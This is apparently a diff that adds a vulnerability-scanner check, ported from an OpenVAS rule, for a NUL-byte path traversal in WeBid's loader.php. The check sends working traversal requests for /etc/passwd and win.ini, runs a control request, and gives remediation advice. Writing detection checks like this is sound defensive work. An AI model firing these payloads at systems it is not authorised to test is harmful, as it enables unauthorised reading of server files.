@@ -1,0 +1,133 @@
+# WeBid <= 1.0.5 loader.php js parameter directory traversal (no CVE)
+#
+# loader.php of WeBid 1.0.5 and earlier includes the file named by the js parameter, so a path traversal ending in
+# "%00.js;" reads local files on PHP builds that still truncate at a NUL byte.
+#
+# Detection (QoD 75), under /WeBid, /webid and the web root:
+#   1. index.php must be a WeBid page (HTTP 200 with ">WeBid<", ">Login<", ">Register now" and ">Sell an item").
+#   2. GET loader.php?js=../../../../../../../../../../../../../../../etc/passwd%00.js; must return a "root:...:0:0:"
+#      entry, or the same traversal to windows/win.ini a "[fonts]" / "[extensions]" section (the NVT's files).
+#   3. Control: the same traversal to a random file name must not return either content.
+# Only reads.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_webid_mult_vuln.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.803053); improvement: absent-file control. Only the directory traversal of the NVT is
+# tested, not its cross-site scripting issues.
+uid: c365b957-0991-4ae7-bb04-005a7838dc6d
+name: "WeBid loader.php js parameter directory traversal"
+description: |
+  WeBid 1.0.5 and earlier include the file named by the js parameter of loader.php without sanitising it, which
+  lets an attacker read local files with a path traversal ending in a NUL byte.
+
+  This check recognises a WeBid installation under /WeBid, /webid and the web root from its index page, then
+  requests loader.php with a traversal to /etc/passwd and to windows/win.ini, after a control request for a random
+  file name that must return neither content, and reports the application when file content comes back. The
+  requests only read.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [webid, php, auction, lfi, path-traversal]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.webidsupport.com/"
+  # OpenVAS/Greenbone NASL 2012/gb_webid_mult_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "nx" + rand_hex(5) }
+    store_as: g
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["/WeBid", "/webid", ""]
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: page
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: page
+
+  - id: passwd
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'page.status == 200 && stridx(page.body, ">WeBid<") >= 0 && stridx(page.body, ">Login<") >= 0 && stridx(page.body, ">Register now") >= 0 && stridx(page.body, ">Sell an item") >= 0'
+    send: "GET {{dir}}/loader.php?js=../../../../../../../../../../../../../../../etc/passwd%00.js; HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: pw
+
+  - id: winini
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'page.status == 200 && stridx(page.body, ">WeBid<") >= 0 && stridx(page.body, ">Login<") >= 0 && stridx(page.body, ">Register now") >= 0 && stridx(page.body, ">Sell an item") >= 0'
+    send: "GET {{dir}}/loader.php?js=../../../../../../../../../../../../../../../windows/win.ini%00.js; HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: wi
+
+  - id: gate
+    action: script
+    code: |
+      let s = |r| if type_of(r.banner) == "string" { r.banner } else { "" };
+      let is_pw = |b| ereg("root:.*:0:0:", b);
+      let is_wi = |b| ereg("\\[(fonts|extensions|mci extensions)\\]", tolower(b));
+      #{ ok: (pw.connected && ereg("^HTTP/1[.][01] 200", s.call(pw)) && is_pw.call(s.call(pw)))
+            || (wi.connected && ereg("^HTTP/1[.][01] 200", s.call(wi)) && is_wi.call(s.call(wi))) }
+    store_as: m
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "m.ok"
+    send: "GET {{dir}}/loader.php?js=../../../../../../../../../../../../../../../etc/{{g.ctl}}%00.js; HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      #{ ok: m.ok && ctl.connected && b != "" && !ereg("root:.*:0:0:", b)
+            && !ereg("\\[(fonts|extensions|mci extensions)\\]", tolower(b)) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "WeBid loader.php js parameter directory traversal"
+        description: "A path traversal in the js parameter of loader.php returned a local system file (a passwd entry or win.ini sections), while the same request for a random file name did not."
+        remediation: "Upgrade WeBid to a release newer than 1.0.5, or remove loader.php, and update PHP so NUL bytes no longer truncate file names."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/loader.php?js=../../../etc/passwd%00.js; on port {{port}} returned a system file; a random file name did not"
+      stop: true
